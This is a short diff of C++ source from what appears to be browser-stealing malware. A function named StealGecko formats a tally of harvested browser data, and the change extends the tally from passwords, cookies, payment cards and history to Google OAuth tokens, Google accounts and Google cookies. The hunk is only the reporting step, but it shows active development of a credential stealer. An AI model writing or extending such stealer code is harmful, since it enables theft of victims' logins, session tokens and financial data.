@@ -499,10 +499,14 @@ void StealGecko(BrowserOut& o) {
     std::string r = "\xF0\x9F\x8C\x90" "Browsers" "\xF0\x9F\x8C\x90" "\n";
     for (auto& s : o.items) {
         r += "  \xE2\x80\xA2" " " + s.name + ": " + std::to_string(s.npw) + " passwords, "
-           + std::to_string(s.nck) + " cookies, " + std::to_string(s.ncard) + " cards\n";
+           + std::to_string(s.nck) + " cookies, " + std::to_string(s.ncard) + " cards, "
+           + std::to_string(s.ngoogle) + " oauth, " + std::to_string(s.ngoogle_acc)
+           + " gacc, " + std::to_string(s.ngoogle_ck) + " gck\n";
     }
     r += "  \xE2\x80\xA2" " Totals: " + std::to_string(o.nbrowsers) + " browsers, "
        + std::to_string(o.npw) + " passwords, " + std::to_string(o.nck) + " cookies, "
-       + std::to_string(o.ncard) + " cards, " + std::to_string(o.nhist) + " history";
+       + std::to_string(o.ncard) + " cards, " + std::to_string(o.nhist) + " history, "
+       + std::to_string(o.ngoogle) + " oauth, " + std::to_string(o.ngoogle_acc)
+       + " gacc, " + std::to_string(o.ngoogle_ck) + " gck";
     o.summary = r;
 }
